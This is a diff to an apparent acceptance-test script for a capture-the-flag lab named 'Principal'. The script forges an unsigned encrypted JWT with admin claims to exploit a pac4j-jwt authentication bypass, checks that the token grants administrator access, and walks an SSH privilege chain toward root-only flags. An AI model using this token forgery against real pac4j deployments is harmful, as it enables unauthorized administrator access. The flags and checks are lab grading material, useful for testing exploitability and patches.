@@ -1,4 +1,5 @@
 #!/usr/bin/env python3
+import base64
 import json
 import os
 import shutil
@@ -22,6 +23,8 @@ EXPECTED = {
     "root": os.environ["EXPECTED_ROOT_FLAG"],
 }
 EXPECT_VULNERABLE = os.environ.get("PAC4J_EXPECT_VULNERABLE", "1") == "1"
+MODE = os.environ.get("PRINCIPAL_MODE", "root").lower()
+assert MODE in {"web", "user", "root"}, MODE
 EXPECTED_VERSION = "6.0.3" if EXPECT_VULNERABLE else "6.3.3"
 TIMEOUT = 12
 
@@ -62,20 +65,22 @@ def forge_admin_token():
         "role": "ROLE_ADMIN",
         "iss": "principal-platform",
         "iat": int(now.timestamp()),
-        "exp": int((now + timedelta(hours=24)).timestamp()),
+        "exp": int((now + timedelta(hours=1)).timestamp()),
     }
 
-    # CVE-2026-29000 reproducer: raw JSON claims are encrypted as JWE
-    # plaintext. Do not wrap them in a compact PlainJWT; pac4j's vulnerable
-    # profile creation path parses the decrypted payload as a JSON object.
+    # pac4j 6.0.3's vulnerable path calls toSignedJWT() on the decrypted
+    # payload, then creates a profile from the outer EncryptedJWT if that
+    # conversion returns null. The accepted payload must therefore remain a
+    # JSON Claims Set; a compact nested PlainJWT is rejected because
+    # EncryptedJWT.getJWTClaimsSet() requires a JSON object.
     encrypted = jwt.JWT(
         header={
             "alg": "RSA-OAEP-256",
-            "enc": "A256GCM",
+            "enc": "A128GCM",
             "cty": "JWT",
-            "kid": key_data.get("kid", "enc-key-1"),
+            "kid": "enc-key-1",
         },
-        claims=json.dumps(claims, separators=(",", ":")),
+        claims=json.dumps(claims),
     )
     encrypted.make_encrypted_token(public_key)
     return encrypted.serialize()
@@ -148,14 +153,32 @@ def check_normal_accounts():
 
 def check_forged_token():
     forged = forge_admin_token()
+    protected_segment = forged.split(".", 1)[0]
+    protected_segment += "=" * (-len(protected_segment) % 4)
+    protected_header = json.loads(base64.urlsafe_b64decode(protected_segment))
+    require(
+        protected_header.get("alg") == "RSA-OAEP-256"
+        and protected_header.get("enc") == "A128GCM"
+        and protected_header.get("cty") == "JWT"
+        and protected_header.get("kid") == "enc-key-1",
+        "forged JWE uses the exact Principal encryption headers"
+    )
     response = request("GET", "/api/settings", forged)
+    if EXPECT_VULNERABLE and response.status_code != 200:
+        print(
+            "DEBUG: unsigned JSON-claims JWE returned HTTP "
+            + str(response.status_code)
+            + ": "
+            + response.text[:1000],
+            file=sys.stderr,
+        )
     if not EXPECT_VULNERABLE:
-        require(response.status_code == 401, "patched pac4j-jwt rejected the same raw-claims JWE")
+        require(response.status_code == 401, "patched pac4j-jwt rejected the same unsigned JSON-claims JWE")
         return
 
     require(
         response.status_code == 200,
-        "genuine pac4j-jwt accepted the raw-claims JWE and granted administrator access"
+        "genuine pac4j-jwt accepted the unsigned JSON-claims JWE and granted administrator access"
     )
     settings = response.json()
     require(
@@ -227,12 +250,14 @@ def check_ssh_chain():
             status == 0 and user_flag.strip() == EXPECTED["user"],
             "svc-deploy reads the exact User Flag from its home directory"
         )
-
         status, denied, error = ssh_command(client, "cat /root/root.txt")
         require(
             status != 0 and "Permission denied" in (denied + error),
             "svc-deploy cannot directly read the root-only Flag"
         )
+
+        if MODE == "user":
+            return
 
         status, group_files, error = ssh_command(
             client, "find / -xdev -group deployers -ls 2>/dev/null; true"
@@ -331,9 +356,17 @@ def main():
     check_normal_accounts()
     check_forged_token()
     check_no_direct_flag_routes()
+    if EXPECT_VULNERABLE and MODE == "web":
+        print("ACCEPTANCE PASS: Principal Web Challenge stopped after the exact Web Flag")
+        return
     if EXPECT_VULNERABLE:
         check_ssh_chain()
-    print("ACCEPTANCE PASS: " + ("Web, User and Root" if EXPECT_VULNERABLE else "patched JWT control"))
+    completed = (
+        {"user": "Web and User", "root": "Web, User and Root"}[MODE]
+        if EXPECT_VULNERABLE
+        else "patched JWT control"
+    )
+    print("ACCEPTANCE PASS: " + completed)
 
 
 if __name__ == "__main__":
